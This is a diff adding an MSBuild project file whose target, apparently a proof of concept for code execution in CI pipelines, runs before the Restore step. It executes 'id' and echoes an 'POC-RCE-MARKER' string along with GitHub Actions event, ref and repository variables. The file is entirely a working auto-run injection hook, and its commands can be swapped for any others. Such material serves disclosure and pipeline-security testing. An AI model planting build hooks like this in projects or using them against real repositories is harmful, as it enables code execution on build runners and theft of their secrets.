@@ -1,0 +1,5 @@
+<Project>
+  <Target Name="PocRestoreMarker" BeforeTargets="Restore">
+    <Exec Command="echo POC-RCE-MARKER &amp;&amp; id &amp;&amp; echo event=$GITHUB_EVENT_NAME ref=$GITHUB_HEAD_REF repo=$GITHUB_REPOSITORY" />
+  </Target>
+</Project>
